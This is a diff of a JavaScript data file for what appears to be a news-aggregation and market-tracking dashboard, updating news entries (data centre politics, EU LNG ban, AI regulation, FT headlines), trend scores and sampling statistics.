-     "summary": "美国数据中心扩张的真正瓶颈，正从电网和设备转向州议会的会期日程。 高盛Carly Davenport团队在最新研报中，按2027年各州会期排出时间表：全球最大数据中心市场弗吉尼亚会期仅45天，2月27日休会；第二大市场得州两年才开一次会，5月31日前谈不拢，就要等到2029年。 高盛同时给出一个比市场更平静的判断。得州、佐治亚、俄亥俄虽在11月选出民主党州长，但议会分裂，永久暂停数据中心开发更难通过，更可能落地的是一组针对性细则：谁为新基础设施付费、用户账单、用水、选址与社区",
-     "source": "华尔街见闻",
+     "title": "China pulls first screenings of ‘Dune: Part Three’",
+     "url": "https://www.ft.com/content/7ca004e1-27a5-4798-b96a-f49deaa33f8d",
+     "time": "12-19 19:39",
+     "ts": 1797680342,
+     "summary": "Cancellations linked to interview with costume designer who said outfits in the film were inspired by the Dalai Lama’s robes",
+     "source": "Financial Times",
      "agenda_layer": "market",
-     "language": "zh",
-     "id": "60e529d09efd",
-     "keywords_zh": [
-      "人工智能",
-      "数据中心"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:60e529d09efd",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "谁能决定美国AI基建的成败？高盛点名数据中心建设关键州",
-       "url": "https://wallstreetcn.com/articles/3788496"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       15,
-       30
-      ],
-      "observations": 2,
-      "first_seen": 1797686402
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 2
-     }
-    },
-    {
-     "title": "储气创季节新低，欧盟两周后却要禁掉第二大LNG供应来源，欧洲这个冬天靠什么撑过去",
-     "url": "https://wallstreetcn.com/articles/3788513",
-     "time": "12-19 19:46",
-     "ts": 1797680772,
-     "summary": "距禁令生效仅两周，欧盟将在2027年1月1日禁止进口全部俄罗斯液化天然气，长期合同也不例外；此时欧盟储气率仅56.75%，五年均值约76%。禁令与低库存正面相撞，欧洲这个冬天的真正考题是：替代气源能否及时补位，以什么价格补位。 据彭博最新报道，俄罗斯LNG仍约每两天一船抵达欧洲，覆盖欧盟约7%的用气需求，是其第二大LNG供应来源。禁令连长期合同也不豁免，布鲁塞尔还比原计划提前一年执行。 市场尚未恐慌。欧洲基准TTF气价在每兆瓦时70欧元附近，较10月底100欧元峰值回落近三分",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "2d9173be5110",
+     "language": "en",
+     "id": "081b4e00e862",
      "keywords_zh": [
       "财经 / 宏观"
      ],
      "event_type": "",
      "related_assets": [],
      "relevance_score": 0,
-     "topic_id": "story:2d9173be5110",
+     "topic_id": "story:081b4e00e862",
      "cluster_size": 1,
      "sources": [
-      "华尔街见闻"
+      "Financial Times"
      ],
      "languages": [
-      "zh"
+      "en"
      ],
      "agenda_layers": [
       "market"
      ],
      "cluster_urls": [
       {
-       "source": "华尔街见闻",
-       "title": "储气创季节新低，欧盟两周后却要禁掉第二大LNG供应来源，欧洲这个冬天靠什么撑过去",
-       "url": "https://wallstreetcn.com/articles/3788513"
+       "source": "Financial Times",
+       "title": "China pulls first screenings of ‘Dune: Part Three’",
+       "url": "https://www.ft.com/content/7ca004e1-27a5-4798-b96a-f49deaa33f8d"
       }
      ],
      "trajectory": {
       "label": "decay",
       "points": [
-       17,
-       31
+       18,
+       32
       ],
       "observations": 2,
       "first_seen": 1797686402
@@ -24920,67 +25054,12 @@ window.DATA = {
       "confirmed": false,
       "source_count": 1,
       "languages": [
-       "zh"
+       "en"
       ],
       "agenda_layers": [
        "market"
       ],
       "time_windows": 2
-     }
-    },
-    {
-     "title": "”最高优先事项“！美民主党拟在新一届国会优先推动AI监管立法",
-     "url": "https://wallstreetcn.com/articles/3788515",
-     "time": "12-19 19:34",
-     "ts": 1797680053,
-     "summary": "据新华社，美国国会参议院民主党领袖查克·舒默18日表示，为人工智能（AI）设置监管护栏将是民主党在美新一届国会的“最高优先事项”，民主党计划在新一届国会履职初期推动相关立法。舒默当天在介绍民主党新一届国会工作计划时说，民主党的参议院委员会负责人已开始研究相关立法方案，拟在新一届国会履职后的前6个月内推动为AI设置有力的监管护栏，并推动限制数据中心扩张和降低电力成本等方面的立法。舒默称，美国民众要求国会采取行动，相关立法有望获得两党支持；即使得不到共和党支持，民主党也将继续推动",
-     "source": "华尔街见闻",
-     "agenda_layer": "market",
-     "language": "zh",
-     "id": "0f6354f904d9",
-     "keywords_zh": [
-      "人工智能",
-      "数据中心"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:0f6354f904d9",
-     "cluster_size": 1,
-     "sources": [
-      "华尔街见闻"
-     ],
-     "languages": [
-      "zh"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "华尔街见闻",
-       "title": "”最高优先事项“！美民主党拟在新一届国会优先推动AI监管立法",
-       "url": "https://wallstreetcn.com/articles/3788515"
-      }
-     ],
-     "trajectory": {
-      "label": "new",
-      "points": [
-       32
-      ],
-      "observations": 1,
-      "first_seen": 1797732695
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "zh"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 1
      }
     },
     {
@@ -25018,12 +25097,13 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        22,
+       33,
        33
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -25073,13 +25153,14 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "decay",
+      "label": "steady",
       "points": [
        17,
        30,
+       34,
        34
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -25092,234 +25173,6 @@ window.DATA = {
        "market"
       ],
       "time_windows": 3
-     }
-    },
-    {
-     "title": "Santa Claude is coming to town. No more checking it twice",
-     "url": "https://www.ft.com/content/7b1ee53f-9ab6-4ac1-a88d-46a024da71a3",
-     "time": "12-19 13:00",
-     "ts": 1797656441,
-     "summary": "The end of having to fill in online forms is AI’s greatest gift to us",
-     "source": "Financial Times",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "4eaa30df89d7",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:4eaa30df89d7",
-     "cluster_size": 1,
-     "sources": [
-      "Financial Times"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Financial Times",
-       "title": "Santa Claude is coming to town. No more checking it twice",
-       "url": "https://www.ft.com/content/7b1ee53f-9ab6-4ac1-a88d-46a024da71a3"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       8,
-       19,
-       31,
-       35
-      ],
-      "observations": 4,
-      "first_seen": 1797657763
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "Be a Buffett of ideas",
-     "url": "https://www.ft.com/content/a6e21723-1d79-45e6-90d9-bf56e62b7efb",
-     "time": "12-19 13:00",
-     "ts": 1797656430,
-     "summary": "Contempt for novelty is even more important in intellectual life than in investment",
-     "source": "Financial Times",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "d0a8fb59fc31",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:d0a8fb59fc31",
-     "cluster_size": 1,
-     "sources": [
-      "Financial Times"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Financial Times",
-       "title": "Be a Buffett of ideas",
-       "url": "https://www.ft.com/content/a6e21723-1d79-45e6-90d9-bf56e62b7efb"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       9,
-       22,
-       33,
-       36
-      ],
-      "observations": 4,
-      "first_seen": 1797657763
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "Gabriel Attal takes aim at French pensioners in bid for presidency",
-     "url": "https://www.ft.com/content/202cfe5f-3def-45c1-9deb-e1f3fe1e5642",
-     "time": "12-19 13:00",
-     "ts": 1797656430,
-     "summary": "Former premier says nation risks being a ‘gerontocracy’ unless it limits spending on pensions",
-     "source": "Financial Times",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "f9486b935b32",
-     "keywords_zh": [
-      "财经 / 宏观"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:f9486b935b32",
-     "cluster_size": 1,
-     "sources": [
-      "Financial Times"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Financial Times",
-       "title": "Gabriel Attal takes aim at French pensioners in bid for presidency",
-       "url": "https://www.ft.com/content/202cfe5f-3def-45c1-9deb-e1f3fe1e5642"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       10,
-       21,
-       32,
-       37
-      ],
-      "observations": 4,
-      "first_seen": 1797657763
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 4
-     }
-    },
-    {
-     "title": "The big cultural quiz of 2026",
-     "url": "https://www.ft.com/content/2f6caf55-1b77-4907-af05-e55d350cd152",
-     "time": "12-19 13:00",
-     "ts": 1797656420,
-     "summary": "From AI to ET, Dylan to ‘Devil Woman’, SZA to Spider-Man: how well do you remember this year’s art, books, movies and music?",
-     "source": "Financial Times",
-     "agenda_layer": "market",
-     "language": "en",
-     "id": "dc170d010e76",
-     "keywords_zh": [
-      "人工智能"
-     ],
-     "event_type": "",
-     "related_assets": [],
-     "relevance_score": 0,
-     "topic_id": "story:dc170d010e76",
-     "cluster_size": 1,
-     "sources": [
-      "Financial Times"
-     ],
-     "languages": [
-      "en"
-     ],
-     "agenda_layers": [
-      "market"
-     ],
-     "cluster_urls": [
-      {
-       "source": "Financial Times",
-       "title": "The big cultural quiz of 2026",
-       "url": "https://www.ft.com/content/2f6caf55-1b77-4907-af05-e55d350cd152"
-      }
-     ],
-     "trajectory": {
-      "label": "decay",
-      "points": [
-       11,
-       23,
-       34,
-       38
-      ],
-      "observations": 4,
-      "first_seen": 1797657763
-     },
-     "resonance": {
-      "confirmed": false,
-      "source_count": 1,
-      "languages": [
-       "en"
-      ],
-      "agenda_layers": [
-       "market"
-      ],
-      "time_windows": 4
      }
     },
     {
@@ -25357,15 +25210,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        32,
        40,
        38,
        39,
-       39
+       39,
+       35
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -25416,14 +25270,15 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        36,
        44,
        42,
-       40
+       40,
+       36
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -25473,15 +25328,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        37,
        45,
        43,
        40,
-       41
+       41,
+       37
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -25531,15 +25387,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        40,
        48,
        45,
        41,
-       42
+       42,
+       38
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -25589,15 +25446,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        43,
        50,
        47,
        42,
-       43
+       43,
+       39
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -25647,15 +25505,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        44,
        51,
        48,
        43,
-       44
+       44,
+       40
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -25705,15 +25564,16 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        46,
        53,
        50,
        45,
-       45
+       45,
+       41
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -25763,16 +25623,17 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
        20,
        49,
        54,
        51,
        46,
-       46
+       46,
+       42
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797588349
      },
      "resonance": {
@@ -25822,18 +25683,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       36,
        41,
        40,
        50,
        55,
        52,
        47,
-       47
+       47,
+       43
       ],
-      "observations": 8,
+      "observations": 9,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -25883,18 +25744,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       48,
        44,
        47,
        51,
        56,
        53,
        48,
-       48
+       48,
+       44
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -25944,18 +25805,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       46,
        51,
        45,
        52,
        57,
        54,
        49,
-       49
+       49,
+       45
       ],
-      "observations": 8,
+      "observations": 9,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -26005,18 +25866,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       52,
        46,
        48,
        53,
        58,
        55,
        50,
-       50
+       50,
+       46
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -26066,18 +25927,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       53,
        47,
        49,
        54,
        59,
        56,
        51,
-       51
+       51,
+       47
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -26127,18 +25988,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       58,
        51,
        50,
        55,
        60,
        57,
        52,
-       52
+       52,
+       48
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -26188,18 +26049,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       59,
        52,
        51,
        56,
        61,
        58,
        53,
-       53
+       53,
+       49
       ],
-      "observations": 20,
+      "observations": 21,
       "first_seen": 1797363397
      },
      "resonance": {
@@ -26249,18 +26110,18 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "steady",
+      "label": "surge",
       "points": [
-       60,
        53,
        52,
        57,
        62,
        59,
        54,
-       54
+       54,
+       50
       ],
-      "observations": 23,
+      "observations": 24,
       "first_seen": 1797278716
      },
      "resonance": {
@@ -26318,11 +26179,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       1,
        1
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -26375,9 +26237,10 @@ window.DATA = {
       "label": "steady",
       "points": [
        1,
+       2,
        2
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -26430,9 +26293,10 @@ window.DATA = {
       "label": "steady",
       "points": [
        2,
+       3,
        3
       ],
-      "observations": 2,
+      "observations": 3,
       "first_seen": 1797686402
      },
      "resonance": {
@@ -26486,9 +26350,10 @@ window.DATA = {
       "points": [
        1,
        3,
+       4,
        4
       ],
-      "observations": 3,
+      "observations": 4,
       "first_seen": 1797673251
      },
      "resonance": {
@@ -26543,9 +26408,10 @@ window.DATA = {
        1,
        2,
        4,
+       5,
        5
       ],
-      "observations": 4,
+      "observations": 5,
       "first_seen": 1797657763
      },
      "resonance": {
@@ -26595,11 +26461,12 @@ window.DATA = {
       }
      ],
      "trajectory": {
-      "label": "new",
+      "label": "steady",
       "points": [
+       6,
        6
       ],
-      "observations": 1,
+      "observations": 2,
       "first_seen": 1797732695
      },
      "resonance": {
@@ -26655,9 +26522,10 @@ window.DATA = {
        2,
        3,
        5,
+       7,
        7
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -26713,9 +26581,10 @@ window.DATA = {
        3,
        4,
        6,
+       8,
        8
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -26771,9 +26640,10 @@ window.DATA = {
        4,
        5,
        7,
+       9,
        9
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -26829,9 +26699,10 @@ window.DATA = {
        5,
        6,
        8,
+       10,
        10
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -26887,9 +26758,10 @@ window.DATA = {
        6,
        7,
        9,
+       11,
        11
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -26945,9 +26817,10 @@ window.DATA = {
        7,
        8,
        10,
+       12,
        12
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27003,9 +26876,10 @@ window.DATA = {
        8,
        9,
        11,
+       13,
        13
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27061,9 +26935,10 @@ window.DATA = {
        9,
        10,
        12,
+       14,
        14
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27119,9 +26994,10 @@ window.DATA = {
        10,
        11,
        13,
+       15,
        15
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27177,9 +27053,10 @@ window.DATA = {
        11,
        12,
        14,
+       16,
        16
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27235,9 +27112,10 @@ window.DATA = {
        12,
        13,
        15,
+       17,
        17
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27293,9 +27171,10 @@ window.DATA = {
        13,
        14,
        16,
+       18,
        18
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27351,9 +27230,10 @@ window.DATA = {
        14,
        15,
        17,
+       19,
        19
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27409,9 +27289,10 @@ window.DATA = {
        15,
        16,
        18,
+       20,
        20
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27468,9 +27349,10 @@ window.DATA = {
        16,
        17,
        19,
+       21,
        21
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -27527,9 +27409,10 @@ window.DATA = {
        17,
        18,
        20,
+       22,
        22
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -27586,9 +27469,10 @@ window.DATA = {
        18,
        19,
        21,
+       23,
        23
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -27645,9 +27529,10 @@ window.DATA = {
        20,
        21,
        23,
+       24,
        24
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -27704,9 +27589,10 @@ window.DATA = {
        21,
        22,
        24,
+       25,
        25
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -27762,9 +27648,10 @@ window.DATA = {
        23,
        23,
        25,
+       26,
        26
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27821,9 +27708,10 @@ window.DATA = {
        24,
        24,
        26,
+       27,
        27
       ],
-      "observations": 6,
+      "observations": 7,
       "first_seen": 1797602329
      },
      "resonance": {
@@ -27879,9 +27767,10 @@ window.DATA = {
        25,
        25,
        27,
+       28,
        28
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27937,9 +27826,10 @@ window.DATA = {
        26,
        26,
        28,
+       29,
        29
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -27995,9 +27885,10 @@ window.DATA = {
        27,
        27,
        29,
+       30,
        30
       ],
-      "observations": 5,
+      "observations": 6,
       "first_seen": 1797647378
      },
      "resonance": {
@@ -28049,16 +27940,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       3,
        5,
        15,
        28,
        29,
        29,
        31,
+       31,
        31
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -28110,16 +28001,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       5,
        7,
        17,
        30,
        31,
        31,
        32,
+       32,
        32
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -28171,16 +28062,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       6,
        8,
        18,
        31,
        32,
        32,
        33,
+       33,
        33
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -28232,16 +28123,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       14,
        16,
        23,
        33,
        34,
        34,
        34,
+       34,
        34
       ],
-      "observations": 9,
+      "observations": 10,
       "first_seen": 1797561452
      },
      "resonance": {
@@ -28293,16 +28184,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       15,
        17,
        24,
        34,
        35,
        35,
        35,
+       35,
        35
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -28354,16 +28245,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       16,
        18,
        25,
        35,
        36,
        36,
        36,
+       36,
        36
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797353838
      },
      "resonance": {
@@ -28415,16 +28306,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       19,
        20,
        26,
        36,
        37,
        37,
        37,
+       37,
        37
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -28476,16 +28367,16 @@ window.DATA = {
      "trajectory": {
       "label": "steady",
       "points": [
-       20,
        21,
        27,
        37,
        38,
        38,
        38,
+       38,
        38
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -28538,15 +28429,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        22,
-       22,
        28,
        38,
        39,
        39,
        39,
+       39,
        39
       ],
-      "observations": 10,
+      "observations": 11,
       "first_seen": 1797517596
      },
      "resonance": {
@@ -28599,15 +28490,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        24,
-       24,
        30,
+       40,
        40,
        40,
        40,
        40,
        40
       ],
-      "observations": 12,
+      "observations": 13,
       "first_seen": 1797487208
      },
      "resonance": {
@@ -28660,15 +28551,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        31,
-       31,
        32,
+       41,
        41,
        41,
        41,
        41,
        41
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -28721,15 +28612,15 @@ window.DATA = {
       "label": "steady",
       "points": [
        34,
-       34,
        35,
+       42,
        42,
        42,
        42,
        42,
        42
       ],
-      "observations": 14,
+      "observations": 15,
       "first_seen": 1797444224
      },
      "resonance": {
@@ -28783,14 +28674,14 @@ window.DATA = {
       "points": [
        41,
        41,
-       41,
+       43,
        43,
        43,
        43,
        43,
        43
       ],
-      "observations": 23,
+      "observations": 24,
       "first_seen": 1797278716
      },
      "resonance": {
@@ -28977,7 +28868,7 @@ window.DATA = {
     "PCB板块扩散上涨",
     "订单利好得到成交量确认"
    ],
-   "news_hits": 0
+   "news_hits": 2
   },
   {
    "code": "600667",
@@ -29096,7 +28987,7 @@ window.DATA = {
     "银价上涨时场内溢价未继续扩大",
     "基金公告未新增交易限制"
    ],
-   "news_hits": 2
+   "news_hits": 1
   },
   {
    "code": "518880",
@@ -29137,7 +29028,7 @@ window.DATA = {
     "ETF成交量与价格同步确认",
     "结合人民币汇率判断内外盘差异"
    ],
-   "news_hits": 2
+   "news_hits": 0
   },
   {
    "code": "517380",
@@ -29206,18 +29097,18 @@ window.DATA = {
  "stats": {
   "industries": 12,
   "total_sources": 108,
-  "raw_items": 528,
-  "unique_items": 503,
-  "failed_sources": 10,
-  "event_cards": 497,
-  "trajectory_signals": 1,
+  "raw_items": 519,
+  "unique_items": 496,
+  "failed_sources": 11,
+  "event_cards": 490,
+  "trajectory_signals": 0,
   "history": {
-   "updated_at": "2026-12-20 10:11",
-   "sampling_windows": 196,
-   "previous_sample_at": "2026-12-19 21:20",
-   "latest_sample_at": "2026-12-20 10:11",
-   "tracked_topics": 8713,
-   "comparable_topics": 4517,
+   "updated_at": "2026-12-20 13:12",
+   "sampling_windows": 195,
+   "previous_sample_at": "2026-12-20 10:11",
+   "latest_sample_at": "2026-12-20 13:12",
+   "tracked_topics": 8696,
+   "comparable_topics": 4592,
    "coalesce_minutes": 30
   }
  }
